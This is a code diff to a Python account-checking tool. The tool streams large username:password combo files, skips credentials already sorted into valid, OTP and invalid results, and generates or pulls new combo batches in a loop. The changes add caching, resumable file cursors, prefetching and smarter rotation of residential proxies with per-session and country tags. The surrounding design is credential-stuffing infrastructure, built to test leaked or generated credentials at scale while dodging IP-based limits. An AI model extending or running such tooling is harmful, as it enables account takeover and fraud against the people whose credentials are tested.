@@ -6,6 +6,7 @@ import asyncio
 import contextlib
 import getpass
 import gzip
+import hashlib
 import ipaddress
 import json
 import os
@@ -47,6 +48,8 @@ _CHUNK_THRESHOLD_BYTES = 2_500_000
 _GEN_CFG_FILE = ".cli_gen_cfg.json"
 _INDUK_PULL_CHUNK_MAX = 50_000
 _SAFE_COMBO_LINE_RE = re.compile(r"^[A-Za-z0-9._@+-]{2,64}:[^\x00-\x20\x7f]{4,64}\Z")
+_DONE_CACHE_LOCK = threading.Lock()
+_DONE_CACHE: dict[str, dict] = {}
 
 
 def _mask_token_display(tok: str) -> str:
@@ -326,6 +329,55 @@ def parse_proxy_line(raw: str, default_scheme: str = "http") -> str:
     return ""
 
 
+def _is_dataimpulse_proxy(proxy_url: str) -> bool:
+    """Return True if proxy_url targets DataImpulse (hostname or '__' user tag)."""
+    try:
+        p = urlparse(proxy_url)
+        host = (p.hostname or "").lower()
+        usr = unquote(p.username) if p.username is not None else ""
+        return ("dataimpulse" in host) or ("__" in usr)
+    except Exception:
+        return "dataimpulse" in str(proxy_url or "").lower()
+
+
+def _proxy_identity(proxy_url: str, protocol: str = "auto") -> tuple[str, int, str]:
+    """Normalize a raw or minted proxy URL to (host, port, base_user) for avoid matching."""
+    try:
+        p = urlparse(proxy_url)
+        host = (p.hostname or "").lower()
+        scheme = (p.scheme or "http").lower()
+        port = p.port
+        is_tprx = ("tprx." in host) or ("trueproxies" in host)
+        if is_tprx and protocol in ("http", "https", "socks5"):
+            if protocol == "socks5":
+                scheme = "socks5"
+                if port in (8080, 8443):
+                    port = 1080
+            elif protocol == "https":
+                scheme = "https"
+                if port in (1080, 8080):
+                    port = 8443
+            elif protocol == "http":
+                scheme = "http"
+                if port in (1080, 8443):
+                    port = 8080
+        if port is None:
+            port = 1080 if scheme in ("socks5", "socks5h") else (8443 if scheme == "https" else 8080)
+        usr = unquote(p.username) if p.username is not None else ""
+        if usr:
+            if "dataimpulse" in host or "__" in usr:
+                usr = re.sub(r"__s\.[a-z0-9]+", "", usr, flags=re.I)
+                usr = re.sub(r"__cr\.[a-z0-9,]+", "", usr, flags=re.I)
+            elif is_tprx or "proxyrack" in host:
+                usr = re.sub(r"(?:-rotate(?=-|$)|-session-[a-z0-9]+|-country-[a-z0-9]+)", "", usr, flags=re.I)
+            else:
+                usr = _SESSION_PLACEHOLDER_RE.sub("{sid}", usr)
+                usr = _STICKY_SUFFIX_RE.sub(r"\g<1>{sid}", usr, count=1)
+        return host, int(port), usr
+    except Exception:
+        return str(proxy_url or "").strip(), 0, ""
+
+
 class LocalProxyPool:
     """In-memory proxy slot minter, rotator, and thread-safe lookup dispatcher (no web server)."""
 
@@ -339,6 +391,7 @@ class LocalProxyPool:
             raise ValueError("Proxy list cannot be empty")
         self.region_mode = "sea" if str(region_mode).lower() == "sea" else "all"
         self.lookup_enabled = bool(lookup_enabled)
+        self._proxy_identities = [_proxy_identity(u, self.protocol) for u in self.proxies]
         self._lock = threading.Lock()
         self._rr = 0
         self._cc_rr = 0
@@ -347,11 +400,19 @@ class LocalProxyPool:
         self._dm_init_err = ""
 
     def mint(self, avoid: str = "") -> str:
+        avoid_id = _proxy_identity(avoid, self.protocol) if avoid else None
         with self._lock:
             n_p = len(self.proxies)
             idx = self._rr % n_p
-            if avoid and n_p > 1 and self.proxies[idx] == avoid:
-                idx = (idx + 1) % n_p
+            if avoid and n_p > 1:
+                if self.proxies[idx] == avoid or (avoid_id is not None and self._proxy_identities[idx] == avoid_id):
+                    for step in range(1, n_p):
+                        cand = (idx + step) % n_p
+                        if self.proxies[cand] != avoid and self._proxy_identities[cand] != avoid_id:
+                            idx = cand
+                            break
+                    else:
+                        idx = (idx + 1) % n_p
             self._rr = (idx + 1) % max(1, n_p)
             base = self.proxies[idx]
             cc_pick = _SEA_PRIMARY[self._cc_rr % len(_SEA_PRIMARY)]
@@ -366,7 +427,11 @@ class LocalProxyPool:
 
             if usr and pwd and ("dataimpulse" in host or "__" in usr):
                 clean_u = re.sub(r"__s\.[a-z0-9]+", "", usr, flags=re.I)
-                return f"{p.scheme or 'http'}://{quote(clean_u, safe='')}__s.{sid}:{quote(pwd, safe='')}@{p.hostname}:{p.port}"
+                if self.region_mode == "sea" and not re.search(r"__cr\.[a-z0-9,]+", clean_u, flags=re.I):
+                    clean_u = f"{clean_u}__cr.{cc_pick.lower()}"
+                scheme = (p.scheme or "http").lower()
+                port = p.port or (1080 if scheme in ("socks5", "socks5h") else (8443 if scheme == "https" else 823))
+                return f"{scheme}://{quote(clean_u, safe='')}__s.{sid}:{quote(pwd, safe='')}@{p.hostname}:{port}"
 
             is_tprx = ("tprx." in host) or ("trueproxies" in host)
             if usr and pwd and ("proxyrack" in host or is_tprx):
@@ -468,16 +533,24 @@ class LocalProxyPool:
         if p == "/lease":
             cnt = max(1, min(128, int((payload or {}).get("count") or 1)))
             slots = [self.mint() for _ in range(cnt)]
+            slot_modes = ["dataimpulse" if _is_dataimpulse_proxy(s) else "vpn" for s in slots]
+            has_di = any(m == "dataimpulse" for m in slot_modes)
+            has_vpn = any(m != "dataimpulse" for m in slot_modes)
+            lease_mode = "hybrid" if (has_di and has_vpn) else ("dataimpulse" if has_di else "vpn")
             return 200, {
                 "lease_id": "local-cli",
                 "proxies": slots,
-                "slot_modes": ["dataimpulse"] * len(slots),
-                "mode": "dataimpulse",
-                "metered": True,
+                "slot_modes": slot_modes,
+                "mode": lease_mode,
+                "metered": has_di,
                 "expires_at": time.time() + 3600.0,
             }
         if p == "/heartbeat":
-            return 200, {"ok": True, "mode": "dataimpulse", "expires_at": time.time() + 3600.0}
+            modes = ["dataimpulse" if _is_dataimpulse_proxy(px) else "vpn" for px in self.proxies]
+            has_di = any(m == "dataimpulse" for m in modes)
+            has_vpn = any(m != "dataimpulse" for m in modes)
+            hb_mode = "hybrid" if (has_di and has_vpn) else ("dataimpulse" if has_di else "vpn")
+            return 200, {"ok": True, "mode": hb_mode, "expires_at": time.time() + 3600.0}
         if p == "/rotate":
             old_px = str((payload or {}).get("proxy") or "").strip()
             return 200, {"ok": True, "proxy": self.mint(avoid=old_px), "expires_at": time.time() + 3600.0}
@@ -603,35 +676,170 @@ def generate_batch_file_induk(
     return len(clean_rows), last_seen_total
 
 
+def _get_done_cached(output_dir: Path) -> set[str]:
+    """Incrementally maintain and cache the checked-account key set for output_dir."""
+    out_key = str(output_dir.resolve())
+    done_files = (obv.FILES["VALID"], obv.FILES["OTP"], obv.FILES["INVALID"], ".done_valid.txt")
+    with _DONE_CACHE_LOCK:
+        entry = _DONE_CACHE.get(out_key)
+        if entry is None:
+            entry = {"done": set(), "files": {}}
+            _DONE_CACHE[out_key] = entry
+        files_meta: dict[str, tuple[int, int, int]] = entry["files"]
+        done_set: set[str] = entry["done"]
+        need_rebuild = False
+        for fn in done_files:
+            fp = output_dir / fn
+            prev = files_meta.get(fn)
+            if not fp.is_file():
+                if prev is not None and prev[0] > 0:
+                    need_rebuild = True
+                    break
+                continue
+            try:
+                st = fp.stat()
+            except OSError:
+                continue
+            if prev is not None:
+                prev_size, prev_mtime_ns, _ = prev
+                if st.st_size < prev_size or (st.st_size == prev_size and st.st_mtime_ns != prev_mtime_ns):
+                    need_rebuild = True
+                    break
+        if need_rebuild:
+            done_set.clear()
+            files_meta.clear()
+        for fn in done_files:
+            fp = output_dir / fn
+            if not fp.is_file():
+                files_meta.pop(fn, None)
+                continue
+            try:
+                st = fp.stat()
+            except OSError:
+                continue
+            prev = files_meta.get(fn)
+            if prev is not None and prev[0] == st.st_size and prev[1] == st.st_mtime_ns:
+                continue
+            start_off = prev[2] if (prev is not None and st.st_size >= prev[2]) else 0
+            try:
+                with fp.open("rb") as fh:
+                    fh.seek(start_off)
+                    at_start = (start_off == 0)
+                    new_off = start_off
+                    while True:
+                        raw_b = fh.readline()
+                        if not raw_b:
+                            break
+                        ln = raw_b.decode("utf-8", errors="ignore")
+                        if at_start:
+                            ln = ln.lstrip("\ufeff")
+                            at_start = False
+                        nk = obv._extract_done_norm_key(ln, fn)
+                        if nk:
+                            done_set.add(nk)
+                        if raw_b.endswith(b"\n"):
+                            new_off = fh.tell()
+                files_meta[fn] = (int(st.st_size), int(st.st_mtime_ns), int(new_off))
+            except OSError:
+                pass
+        return set(done_set)
+
+
 def _unchecked_count(combo_file: Path, output_dir: Path) -> int:
     if not combo_file.is_file():
         return 0
-    prev_out = obv.OUTPUT_DIR
-    obv.OUTPUT_DIR = str(output_dir)
-    try:
-        combos = obv.load_combos(str(combo_file))
-        done = obv.load_done()
-        return sum(1 for u, pw in combos if obv._norm_combo_key(u, pw) not in done)
-    finally:
-        obv.OUTPUT_DIR = prev_out
-
-
-def _write_unchecked_chunk(combo_file: Path, chunk_file: Path, output_dir: Path, limit: int) -> int:
-    """Stream up to `limit` unchecked lines from a large combo_file into chunk_file without loading all lines into RAM."""
-    if not combo_file.is_file():
-        return 0
-    prev_out = obv.OUTPUT_DIR
-    obv.OUTPUT_DIR = str(output_dir)
-    try:
-        done = obv.load_done()
-    finally:
-        obv.OUTPUT_DIR = prev_out
-
-    picked: list[str] = []
-    seen_slice: set[str] = set()
+    done = _get_done_cached(output_dir)
+    seen: set[str] = set()
+    unchecked = 0
     with combo_file.open("r", encoding="utf-8-sig", errors="ignore") as fh:
         for raw in fh:
             ln = raw.strip()
+            if not ln or ln.startswith("#") or ":" not in ln:
+                continue
+            u, pw = ln.split(":", 1)
+            u, pw = u.strip(), pw.strip()
+            if not u or not pw:
+                continue
+            k = obv._norm_combo_key(u, pw)
+            if k in seen:
+                continue
+            seen.add(k)
+            if k not in done:
+                unchecked += 1
+    return unchecked
+
+
+def _combo_file_fingerprint(combo_file: Path, output_dir: Path) -> dict[str, object]:
+    st = combo_file.stat()
+    with combo_file.open("rb") as fh:
+        hdr_hash = hashlib.sha256(fh.read(4096)).hexdigest()
+    return {
+        "path": str(combo_file.resolve()),
+        "size": int(st.st_size),
+        "mtime_ns": int(st.st_mtime_ns),
+        "header_hash": hdr_hash,
+        "output_dir": str(output_dir.resolve()),
+    }
+
+
+def _read_cursor_offset(cursor_file: Path, fp_meta: dict[str, object]) -> int:
+    if not cursor_file.is_file():
+        return 0
+    try:
+        data = json.loads(cursor_file.read_text(encoding="utf-8"))
+        if not isinstance(data, dict):
+            return 0
+        if all(data.get(k) == fp_meta[k] for k in ("path", "size", "mtime_ns", "header_hash", "output_dir")):
+            off = int(data.get("offset") or 0)
+            if 0 <= off <= int(fp_meta["size"]):  # type: ignore[arg-type]
+                return off
+    except Exception:
+        pass
+    return 0
+
+
+def _save_cursor_offset(cursor_file: Path, fp_meta: dict[str, object], offset: int) -> None:
+    cursor_file.parent.mkdir(parents=True, exist_ok=True)
+    tmp_p = cursor_file.with_suffix(".tmp")
+    payload = dict(fp_meta)
+    payload["offset"] = max(0, int(offset))
+    tmp_p.write_text(json.dumps(payload, separators=(",", ":")), encoding="utf-8")
+    os.replace(tmp_p, cursor_file)
+
+
+def _write_unchecked_chunk(
+    combo_file: Path,
+    chunk_file: Path,
+    output_dir: Path,
+    limit: int,
+    *,
+    cursor_file: Path | None = None,
+    start_offset: int | None = None,
+    persist_cursor: bool = True,
+    out_next_offset: list[int] | None = None,
+) -> int:
+    """Stream up to `limit` unchecked lines from a large combo_file using an O(1) byte-offset cursor."""
+    if not combo_file.is_file():
+        return 0
+    done = _get_done_cached(output_dir)
+    c_file = cursor_file or (chunk_file.parent / ".cli_file_cursor.json")
+    fp_meta = _combo_file_fingerprint(combo_file, output_dir)
+    cur_offset = max(0, int(start_offset)) if start_offset is not None else _read_cursor_offset(c_file, fp_meta)
+
+    picked: list[str] = []
+    seen_slice: set[str] = set()
+    with combo_file.open("rb") as fh:
+        fh.seek(cur_offset)
+        at_start = (cur_offset == 0)
+        while len(picked) < limit:
+            raw_b = fh.readline()
+            if not raw_b:
+                break
+            ln = raw_b.decode("utf-8", errors="ignore")
+            if at_start:
+                ln = ln.lstrip("\ufeff")
+                at_start = False
+            ln = ln.strip()
             if not ln or ln.startswith("#") or ":" not in ln:
                 continue
             u, pw = ln.split(":", 1)
@@ -643,8 +851,13 @@ def _write_unchecked_chunk(combo_file: Path, chunk_file: Path, output_dir: Path,
                 continue
             seen_slice.add(k)
             picked.append(f"{u}:{pw}")
-            if len(picked) >= limit:
-                break
+        end_offset = fh.tell()
+
+    if out_next_offset is not None:
+        out_next_offset[:] = [end_offset]
+    if persist_cursor:
+        with contextlib.suppress(OSError):
+            _save_cursor_offset(c_file, fp_meta, end_offset)
 
     if not picked:
         return 0
@@ -1041,26 +1254,75 @@ async def run_cli_session(cfg: dict) -> None:
                 if c_path_obj.stat().st_size > _CHUNK_THRESHOLD_BYTES:
                     file_out = Path(cfg["out_dir"] or str(BASE_DIR / "output" / c_path_obj.stem))
                     chunk_file = BASE_DIR / ".cli_file_chunk.txt"
+                    chunk_next_file = BASE_DIR / ".cli_file_chunk_next.txt"
+                    cursor_file = chunk_file.parent / ".cli_file_cursor.json"
                     chunk_limit = min(max(int(cfg.get("batch_size") or 10000), 1000), 25000)
                     slice_idx = 0
                     st = "DONE"
+                    prefetched_slice: tuple[int, int] | None = None
+                    fp_meta = await asyncio.to_thread(_combo_file_fingerprint, c_path_obj, file_out)
+
+                    def _prefetch_slice_sync(cur_off: int) -> tuple[int, int]:
+                        next_off_box: list[int] = [cur_off]
+                        n = _write_unchecked_chunk(
+                            c_path_obj,
+                            chunk_next_file,
+                            file_out,
+                            chunk_limit,
+                            cursor_file=cursor_file,
+                            start_offset=cur_off,
+                            persist_cursor=False,
+                            out_next_offset=next_off_box,
+                        )
+                        return n, next_off_box[0]
+
                     while not sig_guard.stop_requested:
                         slice_idx += 1
-                        rem_chunk = await asyncio.to_thread(_unchecked_count, chunk_file, file_out)
-                        if sig_guard.stop_requested:
-                            break
-                        if rem_chunk > 0:
-                            obv.p_out(f"\n{obv.c(obv.CYAN)}[*] File Slice #{slice_idx}: melanjutkan {rem_chunk:,} akun tersisa dari {c_path_obj.name}...{obv.W}")
-                        else:
-                            n_pick = await asyncio.to_thread(_write_unchecked_chunk, c_path_obj, chunk_file, file_out, chunk_limit)
-                            if sig_guard.stop_requested:
-                                break
+                        if prefetched_slice is not None:
+                            n_pick, next_off = prefetched_slice
+                            prefetched_slice = None
                             if n_pick <= 0:
                                 with contextlib.suppress(OSError):
                                     chunk_file.unlink()
+                                with contextlib.suppress(OSError):
+                                    chunk_next_file.unlink()
                                 break
+                            os.replace(chunk_next_file, chunk_file)
+                            await asyncio.to_thread(_save_cursor_offset, cursor_file, fp_meta, next_off)
                             obv.p_out(f"\n{obv.c(obv.GREEN)}[*] File Slice #{slice_idx}: memuat {n_pick:,} akun belum dicek dari {c_path_obj.name}...{obv.W}")
-                        st = await _run_batch(str(chunk_file), out_ovr=str(file_out))
+                        else:
+                            rem_chunk = await asyncio.to_thread(_unchecked_count, chunk_file, file_out)
+                            if sig_guard.stop_requested:
+                                break
+                            if rem_chunk > 0:
+                                obv.p_out(f"\n{obv.c(obv.CYAN)}[*] File Slice #{slice_idx}: melanjutkan {rem_chunk:,} akun tersisa dari {c_path_obj.name}...{obv.W}")
+                            else:
+                                n_pick = await asyncio.to_thread(
+                                    _write_unchecked_chunk, c_path_obj, chunk_file, file_out, chunk_limit, cursor_file=cursor_file
+                                )
+                                if sig_guard.stop_requested:
+                                    break
+                                if n_pick <= 0:
+                                    with contextlib.suppress(OSError):
+                                        chunk_file.unlink()
+                                    break
+                                obv.p_out(f"\n{obv.c(obv.GREEN)}[*] File Slice #{slice_idx}: memuat {n_pick:,} akun belum dicek dari {c_path_obj.name}...{obv.W}")
+
+                        cur_off = await asyncio.to_thread(_read_cursor_offset, cursor_file, fp_meta)
+                        prefetch_task = asyncio.create_task(asyncio.to_thread(_prefetch_slice_sync, cur_off))
+                        try:
+                            st = await _run_batch(str(chunk_file), out_ovr=str(file_out))
+                        finally:
+                            if sig_guard.stop_requested or st in ("ABORTED", "VPN_LEASE_LOST", "QUOTA_EXCEEDED", "STOPPED"):
+                                if not prefetch_task.done():
+                                    prefetch_task.cancel()
+                                with contextlib.suppress(asyncio.CancelledError, Exception):
+                                    await prefetch_task
+                                with contextlib.suppress(OSError):
+                                    chunk_next_file.unlink()
+                            else:
+                                with contextlib.suppress(asyncio.CancelledError, Exception):
+                                    prefetched_slice = await prefetch_task
                         if sig_guard.stop_requested or st in ("ABORTED", "VPN_LEASE_LOST", "QUOTA_EXCEEDED", "STOPPED"):
                             break
                         await asyncio.sleep(1.0)
@@ -1070,7 +1332,30 @@ async def run_cli_session(cfg: dict) -> None:
                     return
 
             out_loop_dir = Path(cfg["out_dir"] or str(BASE_DIR / "output" / "auto_loop"))
+            loop_next_file = BASE_DIR / ".cli_loop_batch_next.txt"
             loop_idx = 0
+            loop_prefetched: tuple[int, int] | None = None
+
+            def _generate_loop_batch_sync(target_file: Path) -> tuple[int, int]:
+                if cfg.get("gen_source") == "induk":
+                    return generate_batch_file_induk(
+                        target_file,
+                        int(cfg["batch_size"]),
+                        induk_url=str(cfg.get("induk_gen_url") or ""),
+                        token=str(cfg.get("induk_gen_token") or ""),
+                        countries=cfg["countries"] or None,
+                        gender=cfg["gender"],
+                        allow_insecure_remote=bool(cfg.get("induk_allow_http", False)),
+                    )
+                gen_cnt = generate_batch_file(
+                    target_file,
+                    int(cfg["batch_size"]),
+                    seen_db=seen_db,
+                    countries=cfg["countries"] or None,
+                    gender=cfg["gender"],
+                )
+                return gen_cnt, 0
+
             while not sig_guard.stop_requested:
                 loop_idx += 1
                 rem = await asyncio.to_thread(_unchecked_count, loop_batch_file, out_loop_dir)
@@ -1079,44 +1364,57 @@ async def run_cli_session(cfg: dict) -> None:
                 if rem > 0:
                     obv.p_out(f"\n{obv.c(obv.CYAN)}[*] Auto-Loop #{loop_idx}: melanjutkan {rem:,} akun tersisa di {loop_batch_file.name}...{obv.W}")
                 else:
-                    if cfg.get("gen_source") == "induk":
+                    if loop_prefetched is not None and loop_next_file.is_file():
+                        gen_n, seen_tot = loop_prefetched
+                        loop_prefetched = None
+                        if gen_n > 0:
+                            os.replace(loop_next_file, loop_batch_file)
+                        else:
+                            with contextlib.suppress(OSError):
+                                loop_next_file.unlink()
+                    else:
+                        loop_prefetched = None
                         try:
-                            gen_n, seen_tot = await asyncio.to_thread(
-                                generate_batch_file_induk,
-                                loop_batch_file,
-                                int(cfg["batch_size"]),
-                                induk_url=str(cfg.get("induk_gen_url") or ""),
-                                token=str(cfg.get("induk_gen_token") or ""),
-                                countries=cfg["countries"] or None,
-                                gender=cfg["gender"],
-                                allow_insecure_remote=bool(cfg.get("induk_allow_http", False)),
-                            )
+                            gen_n, seen_tot = await asyncio.to_thread(_generate_loop_batch_sync, loop_batch_file)
                         except Exception as exc:
                             obv.p_out(f"{obv.c(obv.RED)}[!] Gagal tarik batch dari Induk Gen DB: {_scrub_secret_text(str(exc), str(cfg.get('induk_gen_token') or ''))}{obv.W}")
                             break
-                        if sig_guard.stop_requested:
-                            break
+                    if sig_guard.stop_requested:
+                        break
+                    if cfg.get("gen_source") == "induk":
                         if gen_n <= 0:
                             obv.p_out(f"{obv.c(obv.GOLD)}[!] Induk Gen DB kehabisan kombinasi baru (seen_total={seen_tot:,}).{obv.W}")
                             break
                         obv.p_out(f"\n{obv.c(obv.GREEN)}[*] Auto-Loop #{loop_idx}: pulled {gen_n:,} akun baru dari Induk (seen_total={seen_tot:,}) -> mulai cek...{obv.W}")
                     else:
-                        gen_n = await asyncio.to_thread(
-                            generate_batch_file,
-                            loop_batch_file,
-                            int(cfg["batch_size"]),
-                            seen_db=seen_db,
-                            countries=cfg["countries"] or None,
-                            gender=cfg["gender"],
-                        )
-                        if sig_guard.stop_requested:
-                            break
                         if gen_n <= 0:
                             obv.p_out(f"{obv.c(obv.GOLD)}[!] Generator kehabisan kombinasi baru di {seen_db.name}.{obv.W}")
                             break
                         obv.p_out(f"\n{obv.c(obv.GREEN)}[*] Auto-Loop #{loop_idx}: generated {gen_n:,} akun baru -> mulai cek...{obv.W}")
 
-                st = await _run_batch(str(loop_batch_file), out_ovr=str(out_loop_dir))
+                loop_prefetch_task: asyncio.Task | None = None
+                if loop_prefetched is None:
+                    loop_prefetch_task = asyncio.create_task(asyncio.to_thread(_generate_loop_batch_sync, loop_next_file))
+                st = ""
+                try:
+                    st = await _run_batch(str(loop_batch_file), out_ovr=str(out_loop_dir))
+                finally:
+                    stop_now = sig_guard.stop_requested or st in ("ABORTED", "VPN_LEASE_LOST", "QUOTA_EXCEEDED", "STOPPED")
+                    if loop_prefetch_task is not None:
+                        if stop_now:
+                            if not loop_prefetch_task.done():
+                                loop_prefetch_task.cancel()
+                            with contextlib.suppress(asyncio.CancelledError, Exception):
+                                await loop_prefetch_task
+                            with contextlib.suppress(OSError):
+                                loop_next_file.unlink()
+                        else:
+                            try:
+                                loop_prefetched = await loop_prefetch_task
+                            except Exception:
+                                loop_prefetched = None
+                                with contextlib.suppress(OSError):
+                                    loop_next_file.unlink()
                 if sig_guard.stop_requested or st in ("ABORTED", "VPN_LEASE_LOST", "QUOTA_EXCEEDED", "STOPPED"):
                     obv.p_out(f"{obv.c(obv.GOLD)}[!] Auto-Loop berhenti karena status={st}.{obv.W}")
                     break
@@ -1155,9 +1453,18 @@ def _run_selftest() -> None:
 
     async def _check_async():
         sc, d = await pool.handle_call("POST", "/lease", {"count": 2})
-        assert sc == 200 and d["mode"] == "dataimpulse" and len(d["proxies"]) == 2
+        assert sc == 200 and d["mode"] == "vpn" and d["slot_modes"] == ["vpn", "vpn"] and len(d["proxies"]) == 2
         sc_r, d_r = await pool.handle_call("POST", "/rotate", {"proxy": "socks5://1.1.1.1:1080"})
         assert sc_r == 200 and d_r["proxy"] != "socks5://1.1.1.1:1080"
+
+        di_pool = LocalProxyPool([
+            "gw.dataimpulse.com:823:u1:p1",
+            "gw.dataimpulse.com:823:u2:p2",
+        ], region_mode="sea")
+        sc_di, d_di = await di_pool.handle_call("POST", "/lease", {"count": 2})
+        assert sc_di == 200 and d_di["mode"] == "dataimpulse" and d_di["slot_modes"] == ["dataimpulse", "dataimpulse"]
+        assert "__cr." in d_di["proxies"][0] and "__s." in d_di["proxies"][0]
+        assert _proxy_identity(di_pool.mint(avoid=d_di["proxies"][0])) != _proxy_identity(d_di["proxies"][0])
 
     asyncio.run(_check_async())
     with tempfile.TemporaryDirectory() as td:
